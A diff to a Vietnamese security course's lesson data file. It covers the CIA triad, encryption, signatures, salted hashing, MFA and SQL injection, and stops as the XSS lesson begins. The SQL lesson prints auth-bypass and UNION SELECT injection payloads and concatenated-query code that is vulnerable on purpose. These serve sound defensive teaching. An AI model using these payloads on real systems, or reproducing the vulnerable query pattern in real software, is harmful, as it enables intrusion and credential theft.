@@ -49,7 +49,12 @@
       "department": "Lớp 67CNTT-ATTT",
       "status": "active",
       "mfaEnabled": true,
-      "completedLessonIds": [1, 2, 3, 5],
+      "completedLessonIds": [
+        1,
+        2,
+        3,
+        5
+      ],
       "createdAt": "2026-09-05T07:45:00Z"
     },
     {
@@ -62,7 +67,12 @@
       "department": "Lớp 67CNTT-ATTT",
       "status": "active",
       "mfaEnabled": false,
-      "completedLessonIds": [1, 2, 4, 6],
+      "completedLessonIds": [
+        1,
+        2,
+        4,
+        6
+      ],
       "createdAt": "2026-09-05T08:00:00Z"
     },
     {
@@ -75,7 +85,14 @@
       "department": "Lớp 67CNTT-ATTT",
       "status": "active",
       "mfaEnabled": true,
-      "completedLessonIds": [1, 2, 3, 4, 5, 7],
+      "completedLessonIds": [
+        1,
+        2,
+        3,
+        4,
+        5,
+        7
+      ],
       "createdAt": "2026-09-05T08:15:00Z"
     },
     {
@@ -88,7 +105,10 @@
       "department": "Lớp 67CNTT-ATTT",
       "status": "active",
       "mfaEnabled": false,
-      "completedLessonIds": [1, 2],
+      "completedLessonIds": [
+        1,
+        2
+      ],
       "createdAt": "2026-09-06T09:10:00Z"
     },
     {
@@ -210,7 +230,80 @@
         "Toàn vẹn (Integrity): Dữ liệu không bị sửa đổi trái phép (dùng hàm băm, chữ ký số).",
         "Sẵn sàng (Availability): Hệ thống luôn phục vụ khi cần (dùng sao lưu, chống DDoS)."
       ],
-      "example": "Khi Ransomware mã hóa máy chủ bệnh viện, hệ thống bị tấn công vào tính Sẵn sàng (và có thể cả Bí mật nếu dữ liệu bị đánh cắp tống tiền)."
+      "example": "Khi Ransomware mã hóa máy chủ bệnh viện, hệ thống bị tấn công vào tính Sẵn sàng (và có thể cả Bí mật nếu dữ liệu bị đánh cắp tống tiền).",
+      "diagram": "assets/images/cia-triad-diagram.svg",
+      "diagramCaption": "Hình 1.1: Mô hình Tam giác CIA (Confidentiality – Integrity – Availability) cùng mối đe dọa và biện pháp bảo vệ tương ứng.",
+      "objectives": [
+        "Giải thích được 3 thuộc tính cốt lõi của An toàn thông tin: Bí mật, Toàn vẹn và Sẵn sàng.",
+        "Phân biệt chính xác 4 khái niệm: Tài sản (Asset), Lỗ hổng (Vulnerability), Mối đe dọa (Threat) và Rủi ro (Risk).",
+        "Ánh xạ được từng cuộc tấn công thực tế (Ransomware, SQLi, MitM) vào thuộc tính CIA bị xâm phạm."
+      ],
+      "sections": [
+        {
+          "heading": "1. Bản chất Tam giác CIA trong mọi hệ thống số",
+          "content": "Mọi quyết định thiết kế bảo mật — từ đặt mật khẩu đăng nhập cho tới triển khai tường lửa WAF — đều xoay quanh việc bảo vệ 3 thuộc tính không thể tách rời của dữ liệu:",
+          "bullets": [
+            "Tính Bí mật (Confidentiality): Ngăn người không có thẩm quyền đọc hoặc trích xuất dữ liệu nhạy cảm (hồ sơ sinh viên, mật khẩu, thông tin thẻ). Công cụ chính: Mã hóa (AES, TLS), Phân quyền RBAC, MFA.",
+            "Tính Toàn vẹn (Integrity): Đảm bảo dữ liệu không bị sửa đổi, chèn thêm hoặc xóa lén trên đường truyền hay trong CSDL. Công cụ chính: Hàm băm SHA-256, Chữ ký số PKI, Nhật ký kiểm toán (Audit Log).",
+            "Tính Sẵn sàng (Availability): Hệ thống luôn hoạt động ổn định, kịp thời khi người dùng hợp lệ cần truy cập. Công cụ chính: Sao lưu 3-2-1, Cân bằng tải, Chống DDoS và Rate-Limiting."
+          ]
+        },
+        {
+          "heading": "2. Phân biệt Tài sản, Lỗ hổng, Mối đe dọa & Rủi ro",
+          "content": "Sinh viên thường nhầm lẫn giữa 'Lỗ hổng' và 'Mối đe dọa'. Trong kỹ thuật đánh giá rủi ro (Risk Assessment), mối quan hệ được biểu diễn bằng công thức: Rủi ro = Khả năng khai thác × Mức độ thiệt hại.",
+          "comparisonTable": {
+            "headers": [
+              "Khái niệm",
+              "Định nghĩa cốt lõi",
+              "Ví dụ trong Cổng Đào tạo Sinh viên"
+            ],
+            "rows": [
+              [
+                "Tài sản (Asset)",
+                "Dữ liệu hoặc hệ thống có giá trị cần bảo vệ",
+                "Bảng điểm sinh viên, CSDL tài khoản, máy chủ LMS"
+              ],
+              [
+                "Lỗ hổng (Vulnerability)",
+                "Điểm yếu trong mã nguồn, cấu hình hoặc con người",
+                "Ghép chuỗi SQL trực tiếp, dùng mật khẩu '123456'"
+              ],
+              [
+                "Mối đe dọa (Threat)",
+                "Tác nhân hoặc sự kiện có thể khai thác lỗ hổng",
+                "Tin tặc chạy SQL Injection, mã độc Ransomware, nhân viên bị lừa Phishing"
+              ],
+              [
+                "Biện pháp (Control)",
+                "Cơ chế kỹ thuật hoặc quy trình giảm thiểu rủi ro",
+                "Prepared Statement, 2FA/FIDO2, sao lưu ngoại tuyến hàng ngày"
+              ]
+            ]
+          }
+        },
+        {
+          "heading": "3. Cân bằng giữa Bảo mật và Trải nghiệm người dùng",
+          "content": "Một hệ thống khóa chặt tuyệt đối nhưng không ai đăng nhập được sẽ đánh mất Tính Sẵn sàng. Kỹ sư An toàn thông tin luôn thiết kế theo nguyên tắc phòng thủ phù hợp mức độ nhạy cảm của dữ liệu (Risk-based Security)."
+        }
+      ],
+      "caseStudy": {
+        "title": "Tình huống thực tế: Cuộc tấn công Ransomware WannaCry vào hệ thống bệnh viện",
+        "story": "Hàng trăm máy chủ bệnh viện không cập nhật bản vá SMBv1 (Lỗ hổng) đã bị mã độc WannaCry (Mối đe dọa) mã hóa toàn bộ hồ sơ bệnh án, khiến bác sĩ không thể tra cứu lịch sử bệnh nhân suốt nhiều ngày.",
+        "lessonLearned": "WannaCry đánh trực diện vào Tính Sẵn sàng (Availability). Biện pháp phòng ngừa sống còn là cập nhật bản vá định kỳ, phân đoạn mạng nội bộ và duy trì bản sao lưu ngoại tuyến (3-2-1)."
+      },
+      "miniQuiz": {
+        "question": "Khi một sinh viên sửa lén gói tin HTTP để đổi điểm thi từ 5.0 thành 9.5 trên đường truyền, thuộc tính nào của Tam giác CIA bị xâm phạm trực tiếp nhất?",
+        "options": [
+          "Tính Toàn vẹn (Integrity)",
+          "Tính Sẵn sàng (Availability)",
+          "Tính Bí mật (Confidentiality)",
+          "Tính Khả chuyển (Portability)"
+        ],
+        "answerIndex": 0,
+        "explanation": "Dữ liệu bị thay đổi trái phép là hành vi phá vỡ Tính Toàn vẹn (Integrity). Sử dụng HTTPS/TLS và chữ ký số sẽ phát hiện và chặn ngay hành vi này."
+      },
+      "practiceLink": "pages/student/student-attack-sim.html?type=MitM",
+      "practiceLabel": "🧪 Thực hành Khai thác Nghe lén MitM (Vi phạm Bí mật)"
     },
     {
       "id": 2,
@@ -225,7 +318,79 @@
         "Bất đối xứng dùng cặp Public/Private Key: giải quyết bài toán trao đổi khóa nhưng chậm hơn nhiều.",
         "Trong thực tế (TLS/HTTPS), RSA/ECDH trao đổi khóa phiên AES, sau đó AES mã hóa toàn bộ dữ liệu."
       ],
-      "example": "Khóa công khai giống ổ khóa mở sẵn ai cũng khóa hộp được; chỉ chủ nhân giữ Khóa bí mật mới mở được hộp."
+      "example": "Khóa công khai giống ổ khóa mở sẵn ai cũng khóa hộp được; chỉ chủ nhân giữ Khóa bí mật mới mở được hộp.",
+      "diagram": "assets/images/crypto-sym-asym.svg",
+      "diagramCaption": "Hình 2.1: So sánh cơ chế Mã hóa Đối xứng (AES chung 1 khóa) với Mã hóa Bất đối xứng (RSA Public/Private Key) và Mã hóa Lai trong HTTPS.",
+      "objectives": [
+        "Phân biệt rạch ròi ưu/nhược điểm giữa Mã hóa Đối xứng (Caesar, AES-256) và Bất đối xứng (RSA, ECC).",
+        "Hiểu bài toán trao đổi khóa và lý do HTTPS/TLS 1.3 luôn dùng cơ chế Mã hóa Lai (Hybrid Encryption).",
+        "Trực tiếp thực hành mã hóa/giải mã AES-256-GCM và Caesar trên phòng Crypto Lab."
+      ],
+      "sections": [
+        {
+          "heading": "1. Mã hóa Đối xứng (Symmetric Encryption): Nhanh nhưng khó chia sẻ khóa",
+          "content": "Trong mã hóa đối xứng, cả người gửi và người nhận sử dụng chung duy nhất một khóa bí mật K. Các thuật toán hiện đại như AES-256-GCM hoặc ChaCha20-Poly1305 có tốc độ xử lý hàng GB/giây nhờ hỗ trợ phần cứng CPU.",
+          "bullets": [
+            "Ưu điểm: Tốc độ cực nhanh, tiêu tốn ít tài nguyên, lý tưởng để mã hóa tệp tin lớn, CSDL và luồng dữ liệu HTTPS.",
+            "Nhược điểm lớn nhất: Bài toán phân phối khóa (Key Distribution) — làm sao gửi khóa K cho người nhận qua Internet mà kẻ nghe lén không bắt được?"
+          ]
+        },
+        {
+          "heading": "2. Mã hóa Bất đối xứng (Asymmetric / Public-Key Cryptography)",
+          "content": "Phát minh mang tính cách mạng của Diffie-Hellman và RSA sử dụng một cặp khóa liên kết toán học: Khóa Công khai (Public Key — công bố rộng rãi) và Khóa Bí mật (Private Key — chủ sở hữu giữ kín tuyệt đối).",
+          "comparisonTable": {
+            "headers": [
+              "Tiêu chí",
+              "Mã hóa Đối xứng (AES-256)",
+              "Mã hóa Bất đối xứng (RSA / ECC)"
+            ],
+            "rows": [
+              [
+                "Số lượng khóa",
+                "1 khóa bí mật dùng chung",
+                "2 khóa (Public Key & Private Key)"
+              ],
+              [
+                "Tốc độ thực thi",
+                "Rất nhanh (gấp ~1000 lần RSA)",
+                "Chậm, tính toán lũy thừa modulo lớn"
+              ],
+              [
+                "Ứng dụng chính",
+                "Mã hóa dữ liệu lớn, ổ đĩa, luồng TLS",
+                "Trao đổi khóa phiên, Chữ ký số, Chứng chỉ SSL"
+              ],
+              [
+                "Rủi ro chính",
+                "Lộ khóa chung trên đường truyền",
+                "Quản lý & bảo vệ Private Key, giả mạo Public Key (cần CA)"
+              ]
+            ]
+          }
+        },
+        {
+          "heading": "3. Mã hóa Lai (Hybrid Encryption) — Cách HTTPS hoạt động mỗi ngày",
+          "content": "Khi bạn truy cập một trang web HTTPS, trình duyệt KHÔNG dùng RSA để mã hóa toàn bộ trang web vì quá chậm. Thay vào đó, quá trình bắt tay TLS sử dụng mật mã bất đối xứng (ECDHE/RSA) để xác thực máy chủ và thống nhất một Khóa phiên (Session Key) tạm thời, sau đó dùng AES-256-GCM mã hóa toàn bộ dữ liệu trao đổi."
+        }
+      ],
+      "caseStudy": {
+        "title": "Tại sao không dùng AES chế độ ECB mà phải dùng AES-GCM?",
+        "story": "Chế độ ECB mã hóa các khối dữ liệu giống nhau thành bản mã giống hệt nhau, làm lộ hoa văn ảnh gốc (ví dụ nổi tiếng ECB Penguin). Chế độ AES-GCM sử dụng thêm Vector khởi tạo ngẫu nhiên (IV/Nonce) và thẻ xác thực (Auth Tag) giúp vừa giữ bí mật vừa phát hiện ngay nếu bản mã bị sửa đổi.",
+        "lessonLearned": "Luôn dùng AES-256-GCM với IV ngẫu nhiên 96-bit cho mỗi lần mã hóa — bạn có thể thử trực tiếp ngay trong Crypto & Auth Lab!"
+      },
+      "miniQuiz": {
+        "question": "Trong giao thức HTTPS (TLS 1.3), vì sao hệ thống kết hợp cả mã hóa bất đối xứng và mã hóa đối xứng?",
+        "options": [
+          "Dùng bất đối xứng để trao đổi khóa phiên an toàn, sau đó dùng đối xứng (AES) để mã hóa dữ liệu nhanh",
+          "Vì trình duyệt không thể chạy AES độc lập",
+          "Để tăng kích thước gói tin mạng lên gấp đôi",
+          "Vì AES không thể giải mã được văn bản tiếng Việt"
+        ],
+        "answerIndex": 0,
+        "explanation": "Mã hóa lai tận dụng ưu điểm trao đổi khóa an toàn của mật mã bất đối xứng và tốc độ siêu nhanh của mật mã đối xứng AES-GCM."
+      },
+      "practiceLink": "pages/student/student-crypto-auth.html",
+      "practiceLabel": "🔐 Mở Crypto Lab thực hành AES-256-GCM & Caesar"
     },
     {
       "id": 3,
@@ -240,7 +405,47 @@
         "Người nhận dùng Public Key của người gửi để kiểm chứng chữ ký khớp với mã băm hiện tại.",
         "Chỉ cần sửa 1 dấu chấm trong văn bản, bước xác minh chữ ký sẽ thất bại ngay lập tức."
       ],
-      "example": "Ứng dụng trong hóa đơn điện tử, ký cam kết Git (GPG Signed Commit) và chứng chỉ SSL/TLS của website."
+      "example": "Ứng dụng trong hóa đơn điện tử, ký cam kết Git (GPG Signed Commit) và chứng chỉ SSL/TLS của website.",
+      "diagram": "assets/images/crypto-sym-asym.svg",
+      "diagramCaption": "Hình 2.2: Quy trình tạo và xác minh Chữ ký số (Digital Signature) kết hợp Hàm băm SHA-256 và Cặp khóa RSA.",
+      "objectives": [
+        "Hiểu rõ sự khác biệt giữa Mã hóa bất đối xứng (bảo mật) và Chữ ký số (xác thực & toàn vẹn).",
+        "Trình bày được 3 tính chất của Chữ ký số: Xác thực nguồn gốc, Toàn vẹn dữ liệu và Chống chối bỏ.",
+        "Giải thích vai trò của Tổ chức chứng thực số (CA) trong hạ tầng khóa công khai PKI."
+      ],
+      "sections": [
+        {
+          "heading": "1. Đảo ngược vai trò cặp khóa: Ký bằng Private, Xác minh bằng Public",
+          "content": "Rất nhiều sinh viên nhầm lẫn giữa mã hóa và ký số. Khi muốn gửi thư BÍ MẬT cho An, bạn mã hóa bằng Public Key của An. Ngược lại, khi muốn KÝ SỐ để chứng minh thư là do chính bạn gửi, bạn băm nội dung thư rồi dùng Private Key của CHÍNH BẠN để ký lên giá trị băm đó.",
+          "bullets": [
+            "Bước 1 (Người gửi): Tính mã băm H = SHA-256(Thông điệp), sau đó tạo Chữ ký S = Sign(H, PrivateKey_Sender).",
+            "Bước 2 (Truyền tải): Gửi cả Thông điệp gốc + Chữ ký S (không cần giấu chữ ký).",
+            "Bước 3 (Người nhận): Tự tính lại H' = SHA-256(Thông điệp nhận được) và giải mã/xác minh S bằng PublicKey_Sender. Nếu khớp → Hợp lệ!"
+          ]
+        },
+        {
+          "heading": "2. Chống chối bỏ (Non-repudiation) & Hạ tầng PKI / Chứng chỉ SSL",
+          "content": "Vì chỉ có duy nhất chủ sở hữu giữ Private Key, họ không thể chối cãi sau khi đã ký hợp đồng điện tử hay hóa đơn. Để đảm bảo Public Key thực sự thuộc về ngân hàng (chứ không phải kẻ tấn công giả mạo), các Tổ chức Chứng thực uy tín (Certificate Authority — CA) sẽ ký cấp Chứng chỉ số X.509 cho tên miền đó."
+        }
+      ],
+      "caseStudy": {
+        "title": "Chữ ký số bảo vệ chuỗi cung ứng phần mềm (Supply Chain Security)",
+        "story": "Mỗi bản cập nhật Windows, ứng dụng điện thoại hoặc gói thư viện đều được nhà phát triển ký số. Nếu máy chủ tải về bị tin tặc chèn mã độc sửa dù chỉ 1 byte trong file cài đặt, hệ điều hành sẽ đối chiếu chữ ký số và phát cảnh báo đỏ ngay lập tức.",
+        "lessonLearned": "Tuyệt đối không cài đặt phần mềm hoặc bấm 'Tiếp tục không an toàn' khi trình duyệt báo chứng chỉ số không hợp lệ."
+      },
+      "miniQuiz": {
+        "question": "Nếu kẻ tấn công sửa số tiền chuyển khoản trong thông điệp từ 5.000.000đ thành 50.000.000đ sau khi người gửi đã ký số, điều gì sẽ xảy ra ở phía người nhận?",
+        "options": [
+          "Mã băm tính lại khác với mã băm trong chữ ký → Xác minh chữ ký THẤT BẠI ngay lập tức",
+          "Chữ ký tự động cập nhật theo số tiền mới",
+          "Người nhận vẫn xác minh thành công nếu không đổi tên người gửi",
+          "Hệ thống tự động mã hóa lại bằng AES"
+        ],
+        "answerIndex": 0,
+        "explanation": "Chữ ký số gắn chặt với giá trị băm SHA-256 của toàn bộ thông điệp gốc; mọi sửa đổi nhỏ nhất đều khiến xác minh thất bại."
+      },
+      "practiceLink": "pages/student/student-crypto-auth.html",
+      "practiceLabel": "✍️ Thực hành Ký số & Giả lập sửa lén thông điệp"
     },
     {
       "id": 4,
@@ -255,7 +460,54 @@
         "Hiệu ứng tuyết lở: thay đổi 1 ký tự làm biến đổi ~50% số bit đầu ra.",
         "Salt ngẫu nhiên cho từng tài khoản khiến hai người dùng trùng mật khẩu vẫn có mã băm hoàn toàn khác nhau."
       ],
-      "example": "Luôn chọn bcrypt, scrypt hoặc Argon2id để băm mật khẩu thay vì MD5/SHA-1."
+      "example": "Luôn chọn bcrypt, scrypt hoặc Argon2id để băm mật khẩu thay vì MD5/SHA-1.",
+      "diagram": "assets/images/hash-avalanche-mfa.svg",
+      "diagramCaption": "Hình 3.1: Cơ chế ghép Salt ngẫu nhiên trước khi băm mật khẩu (Argon2id/SHA-256) nhằm vô hiệu hóa Rainbow Table.",
+      "objectives": [
+        "Phân biệt rạch ròi giữa Mã hóa (2 chiều, có khóa giải mã) và Hàm băm mật mã (1 chiều, không thể dịch ngược).",
+        "Chứng minh Hiệu ứng Tuyết lở (Avalanche Effect) bằng SHA-256 thực tế.",
+        "Giải thích vì sao lưu mật khẩu bắt buộc phải có Salt ngẫu nhiên và dùng thuật toán chậm (bcrypt/Argon2id)."
+      ],
+      "sections": [
+        {
+          "heading": "1. 4 Tính chất Bắt buộc của Hàm băm Mật mã (Cryptographic Hash)",
+          "content": "Hàm băm biến dữ liệu đầu vào dài bất kỳ (1 ký tự hay 1 bộ phim 4GB) thành một 'dấu vân tay số' có độ dài cố định (SHA-256 luôn tạo đúng 256 bit = 64 ký tự Hex):",
+          "bullets": [
+            "Tính tất định: Cùng 1 đầu vào luôn cho ra đúng 1 mã băm duy nhất.",
+            "Kháng tiền ảnh (Một chiều): Từ mã băm không thể tính ngược lại mật khẩu gốc.",
+            "Hiệu ứng Tuyết lở (Avalanche Effect): Chỉ đổi 1 ký tự (hoặc 1 bit) ở đầu vào làm thay đổi xấp xỉ 50% số bit đầu ra.",
+            "Kháng va chạm (Collision Resistance): Gần như bất khả thi để tìm 2 dữ liệu khác nhau có cùng mã băm (MD5 và SHA-1 đã bị phá vỡ tính chất này nên bị loại bỏ)."
+          ]
+        },
+        {
+          "heading": "2. Sai lầm kinh điển khi lưu mật khẩu & Sức mạnh của Salt",
+          "content": "Nếu lập trình viên chỉ lưu SHA-256(password) không có Salt, kẻ tấn công lấy được CSDL chỉ cần tra bảng băm tính sẵn (Rainbow Table) trong vài giây để tìm ra hàng triệu mật khẩu phổ biến.",
+          "codeComparison": {
+            "badLabel": "❌ Lỗi bảo mật: Lưu bản rõ hoặc SHA-256 không Salt",
+            "badCode": "// Nguy hiểm: hai user dùng chung '123456' ra cùng 1 hash!\nconst hash = sha256(userPassword);\ndb.saveUser(email, hash);",
+            "goodLabel": "✅ Chuẩn an toàn: Argon2id / bcrypt tự sinh Salt riêng",
+            "goodCode": "// Mỗi user có 16-byte Salt ngẫu nhiên & chi phí tính toán cao\nconst hash = await argon2.hash(userPassword, { type: argon2id });\ndb.saveUser(email, hash);"
+          }
+        }
+      ],
+      "caseStudy": {
+        "title": "Sự cố rò rỉ 117 triệu mật khẩu LinkedIn (2012)",
+        "story": "CSDL mật khẩu bị đánh cắp chỉ được băm bằng SHA-1 không có Salt. Chỉ trong vài ngày, hơn 90% mật khẩu người dùng đã bị bẻ khóa bằng GPU và bảng tra cứu.",
+        "lessonLearned": "Không bao giờ dùng MD5/SHA-1/SHA-256 trần cho mật khẩu; luôn dùng Argon2id hoặc bcrypt có Salt riêng cho từng tài khoản."
+      },
+      "miniQuiz": {
+        "question": "Vai trò chính của chuỗi Salt ngẫu nhiên khi lưu trữ mật khẩu người dùng trong CSDL là gì?",
+        "options": [
+          "Làm cho hai mật khẩu giống hệt nhau tạo ra hai mã băm hoàn toàn khác nhau, vô hiệu hóa Rainbow Table",
+          "Giúp quản trị viên dễ dàng giải mã ngược lại mật khẩu khi người dùng quên",
+          "Nén dung lượng mật khẩu nhỏ hơn để tiết kiệm ổ cứng",
+          "Thay thế hoàn toàn giao thức HTTPS"
+        ],
+        "answerIndex": 0,
+        "explanation": "Salt duy nhất cho mỗi người dùng buộc kẻ tấn công phải bẻ khóa từng tài khoản riêng lẻ thay vì tra cứu 1 lần bằng Rainbow Table."
+      },
+      "practiceLink": "pages/student/student-crypto-auth.html",
+      "practiceLabel": "⚡ Đo Hiệu ứng Tuyết lở SHA-256 & Thử ghép Salt"
     },
     {
       "id": 5,
@@ -270,7 +522,70 @@
         "MFA kết hợp ít nhất 2 yếu tố độc lập: Biết (Password) + Có (TOTP/FIDO2) + Sinh trắc.",
         "Khóa cứng FIDO2/Passkey chống được trang web Phishing giả mạo, còn SMS OTP vẫn có nguy cơ bị lừa nhập hoặc SIM Swap."
       ],
-      "example": "Cụm từ 'CaPheSuaDa#2026!HaNoi' đạt > 110 bits entropy, vượt xa mật khẩu ngắn 'P@ss1234'."
+      "example": "Cụm từ 'CaPheSuaDa#2026!HaNoi' đạt > 110 bits entropy, vượt xa mật khẩu ngắn 'P@ss1234'.",
+      "diagram": "assets/images/hash-avalanche-mfa.svg",
+      "diagramCaption": "Hình 3.2: Mô hình Xác thực Đa yếu tố (MFA) kết hợp 3 nhóm nhân tố và đánh giá sức chống chịu Phishing.",
+      "objectives": [
+        "Tính được độ đo Entropy mật khẩu theo công thức E = L × log2(N) và áp dụng chuẩn NIST SP 800-63B.",
+        "Hiểu vì sao Cụm mật khẩu dài (Passphrase) vượt trội hơn mật khẩu ngắn khó nhớ.",
+        "So sánh sức chống chịu của SMS OTP, Authenticator TOTP và Khóa cứng FIDO2/Passkey trước tấn công Phishing."
+      ],
+      "sections": [
+        {
+          "heading": "1. Độ dài đánh bại sự phức tạp: Tư duy NIST SP 800-63B",
+          "content": "Công thức Entropy E = L × log₂(N) cho thấy độ dài L tăng theo hàm mũ không gian tìm kiếm. Một mật khẩu ngắn 8 ký tự như 'P@ss123!' chỉ mất vài giờ để GPU thử hết, trong khi một cụm từ 18 ký tự dễ nhớ như 'TraDa#HaNoi!2026@TLU' đạt trên 110 bits entropy — bất khả thi để dò vét."
+        },
+        {
+          "heading": "2. So sánh các phương thức Xác thực 2 lớp (2FA / MFA)",
+          "content": "Không phải mọi loại 2FA đều an toàn như nhau trước các cuộc tấn công hiện đại:",
+          "comparisonTable": {
+            "headers": [
+              "Phương thức 2FA",
+              "Chống Brute-Force",
+              "Chống SIM Swap",
+              "Chống Phishing Web Giả"
+            ],
+            "rows": [
+              [
+                "SMS OTP (Tin nhắn)",
+                "Tốt",
+                "Kém (dễ bị chiếm SIM)",
+                "Kém (nạn nhân nhập OTP lên web giả)"
+              ],
+              [
+                "App Authenticator (TOTP)",
+                "Rất tốt",
+                "Rất tốt",
+                "Trung bình (có thể bị lừa nhập mã 6 số)"
+              ],
+              [
+                "FIDO2 / Passkey (WebAuthn)",
+                "Tuyệt đối",
+                "Tuyệt đối",
+                "Tuyệt đối (ràng buộc mật mã đúng tên miền thật!)"
+              ]
+            ]
+          }
+        }
+      ],
+      "caseStudy": {
+        "title": "Google triệt tiêu thành công 100% tấn công chiếm tài khoản nhân viên nhờ FIDO2",
+        "story": "Sau khi yêu cầu hơn 85.000 nhân viên chuyển từ SMS/TOTP sang khóa bảo mật phần cứng FIDO2 (Security Key), Google ghi nhận 0 vụ chiếm đoạt tài khoản qua Phishing thành công kể từ năm 2017.",
+        "lessonLearned": "Hãy bật tối thiểu TOTP Authenticator cho mọi tài khoản quan trọng và nâng cấp lên Passkey/FIDO2 bất cứ khi nào dịch vụ hỗ trợ."
+      },
+      "miniQuiz": {
+        "question": "Tại sao Khóa bảo mật FIDO2 / Passkey có thể chống lại trang web Phishing giả mạo tinh vi tốt hơn SMS OTP?",
+        "options": [
+          "Vì FIDO2 kiểm chứng mật mã gắn chặt với đúng tên miền (Origin) thật của trang web",
+          "Vì FIDO2 gửi mã dài 12 chữ số qua tin nhắn",
+          "Vì FIDO2 không cần kết nối Internet",
+          "Vì FIDO2 tự động đổi mật khẩu mỗi 10 giây"
+        ],
+        "answerIndex": 0,
+        "explanation": "Khóa FIDO2/WebAuthn chỉ ký xác thực cho đúng tên miền đã đăng ký (VD: github.com) và từ chối ký trên tên miền giả (g1thub.tk)."
+      },
+      "practiceLink": "pages/student/student-crypto-auth.html",
+      "practiceLabel": "🌳 Mở Cây Mật khẩu AI-1 & Ma trận MFA"
     },
     {
       "id": 6,
@@ -285,7 +600,56 @@
         "Payload kinh điển: ' OR '1'='1 -- làm mệnh đề WHERE luôn đúng.",
         "Prepared Statement tách hoàn toàn cấu trúc câu lệnh SQL và giá trị tham số."
       ],
-      "example": "Thay vì \"WHERE user='\" + u + \"'\", luôn dùng \"WHERE user = ?\" kèm mảng tham số."
+      "example": "Thay vì \"WHERE user='\" + u + \"'\", luôn dùng \"WHERE user = ?\" kèm mảng tham số.",
+      "diagram": "assets/images/sqli-exploit-diagram.svg",
+      "diagramCaption": "Hình 4.1: Giải phẫu cấu trúc câu lệnh SQL bị phá vỡ bởi payload ' OR '1'='1' -- so với Prepared Statement (?).",
+      "objectives": [
+        "Giải thích chính xác cơ chế tiêm mã SQL (SQL Injection) làm thay đổi cây cú pháp truy vấn.",
+        "Thực hành khai thác trực tiếp 2 kỹ thuật kinh điển: Vượt đăng nhập (Auth Bypass) và Trích xuất bảng ẩn (UNION SELECT).",
+        "Viết đúng mã nguồn phòng thủ bằng Prepared Statements / Parameterized Queries."
+      ],
+      "sections": [
+        {
+          "heading": "1. Vì sao SQL Injection đứng đầu bảng OWASP nhiều năm liền?",
+          "content": "Bản chất của SQL Injection là sự trộn lẫn giữa Kênh Điều khiển (câu lệnh SQL của lập trình viên) và Kênh Dữ liệu (chuỗi người dùng nhập vào ô input). Khi lập trình viên dùng dấu cộng (+) nối chuỗi, ký tự nháy đơn (') của kẻ tấn công sẽ thoát khỏi vùng dữ liệu và trở thành lệnh SQL thật.",
+          "bullets": [
+            "Payload Auth Bypass: ' OR '1'='1' -- đóng chuỗi username, chèn điều kiện luôn ĐÚNG và dùng '--' chú thích bỏ phần kiểm tra mật khẩu.",
+            "Payload UNION SELECT: ' UNION SELECT username, password_hash, secret FROM admin_vault -- ghép thêm dữ liệu từ bảng nhạy cảm khác trả về thẳng giao diện web!"
+          ]
+        },
+        {
+          "heading": "2. So sánh Mã nguồn Lỗi vs Mã nguồn Phòng thủ Chuẩn",
+          "content": "Biện pháp triệt để nhất KHÔNG phải là lọc vài từ khóa như 'OR' hay 'SELECT' (dễ bị lách), mà là dùng Prepared Statements (Truy vấn tham số hóa):",
+          "codeComparison": {
+            "badLabel": "❌ Code Lỗi: Ghép chuỗi SQL trực tiếp",
+            "badCode": "const sql = \"SELECT * FROM users WHERE username='\" + user + \"' AND pass='\" + pass + \"'\";\nconst rows = db.query(sql); // Payload phá vỡ cấu trúc SQL!",
+            "goodLabel": "✅ Code An toàn: Prepared Statement (?)",
+            "goodCode": "const sql = \"SELECT * FROM users WHERE username = ? AND pass_hash = ?\";\nconst rows = db.execute(sql, [user, hashPass(pass)]); // An toàn 100%"
+          }
+        },
+        {
+          "heading": "3. Các lớp phòng thủ bổ sung (Defense-in-Depth)",
+          "content": "Bên cạnh Prepared Statements, hệ thống thực tế cần: (1) Kiểm tra định dạng đầu vào theo Allowlist, (2) Tài khoản kết nối CSDL chỉ có quyền tối thiểu (Least Privilege — không dùng root/sa), và (3) Tắt thông báo lỗi SQL chi tiết ra trình duyệt."
+        }
+      ],
+      "caseStudy": {
+        "title": "Bài học từ các vụ rò rỉ dữ liệu qua ô Tìm kiếm & Form Đăng nhập",
+        "story": "Rất nhiều cổng thông tin cũ bị tin tặc dùng công cụ tự động (sqlmap) phát hiện lỗ hổng SQLi chỉ từ một tham số ?id=12 trên URL, từ đó tải toàn bộ danh sách tài khoản khách hàng chỉ trong vài phút.",
+        "lessonLearned": "Mọi đầu vào từ người dùng (Form, URL query, Cookie, HTTP Header) đều không đáng tin cậy và bắt buộc phải đi qua Parameterized Query."
+      },
+      "miniQuiz": {
+        "question": "Trong payload SQL Injection \"admin' --\", ký tự \"--\" có tác dụng gì đối với câu lệnh SQL phía máy chủ?",
+        "options": [
+          "Biến toàn bộ phần câu lệnh phía sau (bao gồm đoạn kiểm tra mật khẩu AND password=...) thành chú thích bị bỏ qua",
+          "Xóa toàn bộ bảng users khỏi cơ sở dữ liệu",
+          "Tự động mã hóa mật khẩu sang SHA-256",
+          "Tăng tốc độ truy vấn CSDL lên gấp đôi"
+        ],
+        "answerIndex": 0,
+        "explanation": "Trong SQL chuẩn, '--' bắt đầu một dòng chú thích, khiến điều kiện kiểm tra mật khẩu phía sau không bao giờ được thực thi."
+      },
+      "practiceLink": "pages/student/student-attack-sim.html?type=SQL%20Injection",
+      "practiceLabel": "⚔️ Thực hành Khai thác SQL Injection Trực tiếp Ngay!"
     },
     {
       "id": 7,
@@ -300,7 +664,52 @@
         "Cấu hình Content-Security-Policy (CSP) và cờ Cookie HttpOnly, Secure, SameSite.",
         "Sinh Anti-CSRF Token ngẫu nhiên cho mọi biểu mẫu thay đổi trạng thái."
       ],
-      "example": "Trong chính dự án SecureLearn, mọi payload XSS mô phỏng đều được đi qua hàm escapeHtml()."
+      "example": "Trong chính dự án SecureLearn, mọi payload XSS mô phỏng đều được đi qua hàm escapeHtml().",
+      "diagram": "assets/images/xss-csrf-diagram.svg",
+      "diagramCaption": "Hình 4.2: Luồng tấn công Stored XSS đánh cắp Cookie qua trình duyệt nạn nhân và CSRF giả mạo yêu cầu chuyển khoản.",
+      "objectives": [
+        "Phân biệt Stored XSS, Reflected XSS và DOM-based XSS.",
+        "Hiểu cách kẻ tấn công lợi dụng XSS đánh cắp Session Cookie và cách CSRF lợi dụng Cookie tự đính kèm.",
+        "Áp dụng đúng bộ 3 phòng thủ: Output Encoding (escapeHtml), Content-Security-Policy (CSP), HttpOnly + Anti-CSRF Token."
+      ],
+      "sections": [
+        {
+          "heading": "1. Cross-Site Scripting (XSS): Khi dữ liệu biến thành mã JavaScript",
